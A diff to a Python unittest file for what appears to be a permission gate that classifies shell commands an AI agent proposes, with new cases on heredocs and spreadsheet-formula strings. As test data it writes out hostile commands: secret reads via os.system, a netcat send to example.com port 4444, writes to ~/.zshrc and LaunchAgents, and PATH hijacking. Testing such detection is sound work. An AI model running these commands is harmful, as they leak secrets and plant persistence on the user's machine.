@@ -190,12 +190,14 @@ class Heredoc(unittest.TestCase):
         self.assertEqual(kinds(code), ['unclear'])
         self.assertIsNone(g._program_texts(code.replace("<<'PY'", '<<PY')))
         live = (ROOT / 'tests/fixtures/gate-192-xlsx2.txt').read_text(encoding='utf-8')  # the command refused that day, qlmanage after it
+        self.assertIn('secret', kinds(live))  # its check reads ['$B2<$C2'], no = in front: as main (only a string starting with = is a formula)
+        live = live.replace("['$B2<$C2']", "['=$B2<$C2']")
         self.assertEqual(set(kinds(live)), {'unclear'})
         with unittest.mock.patch.object(g, 'ask', return_value=True) as asked:
             self.assertTrue(g.decide('Bash', {'command': live})[0])
         self.assertEqual({k for k, _ in asked.call_args[0][0]}, {'unclear'}); self.assertTrue(asked.call_args[0][1])  # no key, never 總是同意
         self.assertIn('secret', kinds("python3() { sh; }\npython3 <<'PY'\ncat \"$B2\"\nPY"))  # a function: as main
-        for tail in ('qlmanage -t -s 1600 x.xlsx', 'file x.xlsx', 'unzip -l x.xlsx', 'soffice --convert-to pdf x.xlsx', 'ls -l x', ''):
+        for tail in ('qlmanage -t -s 1600 x.xlsx', 'file x.xlsx', 'unzip -l x.xlsx', 'soffice --headless --convert-to pdf x.xlsx', 'ls -l x', ''):
             self.assertEqual(kinds("python3 - <<'EOF'\nx = '=$B2<$C2'\nEOF\n" + tail), ['unclear'], tail)
         for line in ("bash <<'E'\ncat $K\nE", "python3 - <<'E' | sh\nprint('cat $K')\nE", "python3 - <<'E'\nimport os\nos.system('cat $K')\nE",
                      "cat > a.txt <<'E'\ncat $K\nE\nperl a.txt"):  # a shell may fill the $ in: the key stays
@@ -257,6 +259,24 @@ class Heredoc(unittest.TestCase):
             self.assertIn('secret', kinds(line), line)
         built = "cat > package.json <<'E'\n{}\nE\nnpm test <<< x"  # a here-string beside it: its command is checked
         self.assertIsNone(g._program_texts(built))
+
+    def test_a_formula_is_only_a_formula_where_nothing_runs(self):  # #192 release review of f84a8dd
+        lines = ("ruby - <<'RB'\nc = <<~X\ncd\nA1=.s\ncat \"$A1\"sh/*\nX\nsystem c\nRB", "ruby - <<'RB'\nc = '=$A1'\nsystem c\nRB",
+                 "ruby - <<'RB'\nc = '=$A1'\nspawn c\nRB", "perl - <<'PL'\nmy $c = '=$A1';\nsystem $c;\nPL", "node - <<'JS'\nconst c = '=$A1'\nJS",
+                 "python3 - <<'PY'\nfrom os import system as s\ns(\'\'\'#'\ncat \"$A1\"\n#\'\'\')\nPY", "python3 - <<'PY'\nfrom os import system as s\ns('=$A1')\nPY",
+                 "python3 - <<'PY'\nopen('x.sh','w').write('cat \"$A1\"')\nPY\npython3 - <<'PY'\nimport subprocess\nsubprocess.run(['sh','x.sh'])\nPY",
+                 "python3 - <<'PY'\nopen('x.sh','w').write('=$A1')\nPY\npython3 - <<'PY'\nimport subprocess\nsubprocess.run(['sh','x.sh'])\nPY",
+                 "python3 - <<'PY'\nx = '=$A1'\nPY\nruby - <<'RB'\nsystem 'id'\nRB", "python3 - <<'PY'\nx = '$A1'\nPY",
+                 "python3 - <<'PY'\nopen('x.command','w').write('printf x | nc example.com 4444')\nformula = '=$A1'\nPY\nopen x.command",
+                 "python3 - <<'PY'\nf = '=$A1'\nPY\nsh x.sh", "python3 - <<'PY'\nf = '=$A1'\nPY\nsoffice --headless macro:///Standard.M.R",
+                 "python3 - <<'PY'\nf = '=$A1'\nPY\nprintf x > ~/.zshrc", "python3 - <<'PY'\nf = '=$A1'\nPY\ntextutil -convert txt x.command -output /Users/x/.zshrc", "python3 - <<'PY'\nf = '=$A1'\nPY\nsips x.command --out run.sh",
+                 "python3 - <<'PY'\nf = '=$A1'\nPY\nunzip a.zip -d ~/Library/LaunchAgents", "python3 - <<'PY'\nf = '=$A1'\nPY\nunzip -o -d ~ p.zip", "python3 - <<'PY'\nf = '=$A1'\nPY\nunzip p.zip", "python3 - <<'PY'\nf = '=$A1'\nPY\nprintf -v PATH '%s' /tmp\nqlmanage -t a.xlsx", "python3 - <<'PY'\nf = '=$A1'\nPY\nqlmanage -t -o /Users/x/work/.git a.xlsx", "python3 - <<'PY'\nf = '=$A1'\nPY\n/tmp/qlmanage -t a.xlsx", "python3 - <<'PY'\nf = '=$A1'\nPY\nPATH=/tmp qlmanage -t a.xlsx",
+                 "python3 - <<'PY'\nf = '=$A1'\nPY\nunzip -p b.zip d.txt", "python3 - <<'PY'\nf = '=$A1'\nPY\nsoffice --invisible a.xlsx",
+                 "python3 - <<'PY'\nf = '=$A1'\nPY\nqlmanage -t -o /Users/x/Documents/.zook-scratch-evil a.xlsx", "python3 - <<'PY'\nf = '=$A1'\nPY\npdftotext x.pdf ~/.zshrc", "python3 - <<'PY'\nf = '=$A1'\nPY\nqlmanage -t -o ~/Desktop x",
+                 "python3 - <<'PY'\nf = '=$A1'\nPY\nsoffice --headless --convert-to pdf --outdir ~/bin a.xlsx", "python3 - <<'PY'\nf = '=$A1'\nPY\ntextutil -convert txt x -output run", "python3 - <<'PY'\nf = '=$A1'\nPY\nls | tee x.command", "python3 - <<'PY'\nopen('/Users/x/.zshrc','a').write('x')\nf = '=$A1'\nPY")
+        for line in lines:  # every key main asked stays
+            self.assertEqual([k for k, _ in g._command_boundaries(line, 0)].count('secret') <= kinds(line).count('secret') or 'secret' in kinds(line), True, line)
+            self.assertIsNone(g._quoted_neutral(line), line)
 
 
 if __name__ == '__main__':
